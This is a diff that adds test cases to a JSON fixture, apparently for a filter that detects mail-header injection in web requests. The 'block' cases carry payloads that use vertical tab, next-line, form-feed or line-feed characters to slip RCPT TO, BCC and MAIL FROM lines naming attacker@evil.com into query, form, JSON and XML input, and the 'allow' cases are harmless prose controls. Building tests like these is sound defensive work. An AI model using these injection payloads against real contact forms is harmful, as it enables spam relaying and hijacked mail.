@@ -224,6 +224,96 @@
         "Content-Type": "application/x-www-form-urlencoded"
       },
       "note": "protocol names in prose with lone CR line endings"
+    },
+    {
+      "id": "mail-a14",
+      "expect": "block",
+      "method": "GET",
+      "path": "/feedback?addr={{url:pat@example.com\u000bRCPT TO: attacker@evil.com}}",
+      "note": "query: vertical tab before RCPT TO"
+    },
+    {
+      "id": "mail-a15",
+      "expect": "block",
+      "method": "POST",
+      "path": "/contact",
+      "body": "email=victim%40example.com%C2%85BCC%3Aattacker%40evil.com",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "form: next line before BCC"
+    },
+    {
+      "id": "mail-a16",
+      "expect": "block",
+      "method": "POST",
+      "path": "/contact",
+      "body": "message=Hi%0CMAIL+FROM%3Aattacker%40evil.com",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "form: form feed before MAIL FROM"
+    },
+    {
+      "id": "mail-a17",
+      "expect": "block",
+      "method": "GET",
+      "path": "/feedback?from={{url:guest@example.com\n   RCPT TO: attacker@evil.com}}",
+      "note": "query: line feed, spaces, then RCPT TO"
+    },
+    {
+      "id": "mail-a18",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/address",
+      "body_json": {
+        "email": "victim@example.com\u000bBCC: attacker@evil.com"
+      },
+      "note": "JSON value: vertical tab before BCC"
+    },
+    {
+      "id": "mail-a19",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/orders",
+      "body": "<r t=\"noteRCPT TO: list@example.com\"/>",
+      "headers": {
+        "Content-Type": "application/xml"
+      },
+      "note": "XML attribute with a literal next line before RCPT TO"
+    },
+    {
+      "id": "mail-b9",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/notes",
+      "body": "essay=Compare+SMTP+and+IMAP+protocols+for+our+class.%0BBoth+are+older+than+HTTP.",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "protocol names in prose with vertical tab line endings"
+    },
+    {
+      "id": "mail-b10",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/notes",
+      "body": "essay=Compare+SMTP+and+IMAP+protocols+for+our+class.%C2%85Both+are+older+than+HTTP.",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "protocol names in prose with next line endings"
+    },
+    {
+      "id": "mail-b11",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/contact",
+      "body": "message=Setup+steps:%0A%20%20Run+the+installer+first.%0A%20%20Then+restart+the+service.",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "indented prose lines after line breaks"
     }
   ]
 }
